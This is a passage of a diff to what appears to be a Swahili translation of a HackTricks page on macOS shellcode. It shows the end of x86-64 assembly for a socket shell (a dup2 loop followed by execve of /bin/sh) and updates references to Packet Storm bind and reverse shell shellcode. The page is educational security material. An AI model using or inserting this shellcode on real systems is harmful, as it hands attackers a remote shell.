+    ;   -> dup2(sockid, 1)
+    ;   -> dup2(sockid, 0)
+    mov  rax, r8
+    mov  al, 0x5a
+    sub  sil, 1
+    syscall
+    test rsi, rsi
+    jne  dup2
 
-; execve("//bin/sh", 0, 0)
-push rsi
-mov  rdi, 0x68732f6e69622f2f
-push rdi
-push rsp
-pop  rdi
-xor  rdx, rdx
-mov  rax, r8
-mov  al, 0x3b
-syscall
+    ; execve("//bin/sh", 0, 0)
+    push rsi
+    mov  rdi, 0x68732f6e69622f2f
+    push rdi
+    push rsp
+    pop  rdi
+    xor  rdx, rdx
+    mov  rax, r8
+    mov  al, 0x3b
+    syscall
 ```
+
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [daem0nc0re/macOS_ARM64_Shellcode - shell.s](https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/shell.s)
-- [2] [Packet Storm - macOS TCP 4444 Bind Shell (Null-Free) Shellcode](https://packetstormsecurity.com/files/151731/macOS-TCP-4444-Bind-Shell-Null-Free-Shellcode.html)
-- [3] [Packet Storm - macOS 127.0.0.1:4444 Reverse Shell Shellcode](https://packetstormsecurity.com/files/151727/macOS-127.0.0.1-4444-Reverse-Shell-Shellcode.html)
+- [1] [Intel - Miongozo ya Wasanidi Programu ya Usanifu wa Intel 64 na IA-32](https://www.intel.com/content/www/us/en/developer/articles/technical/intel-sdm.html)
+- [2] [Packet Storm - Msimbo wa ganda wa macOS wa ganda linalosikiliza kwenye mlango wa TCP 4444 (bila alama batili)](https://packetstormsecurity.com/files/151731/macOS-TCP-4444-Bind-Shell-Null-Free-Shellcode.html)
+- [3] [Packet Storm - Msimbo wa ganda wa macOS wa ganda la kinyume la 127.0.0.1:4444](https://packetstormsecurity.com/files/151727/macOS-127.0.0.1-4444-Reverse-Shell-Shellcode.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
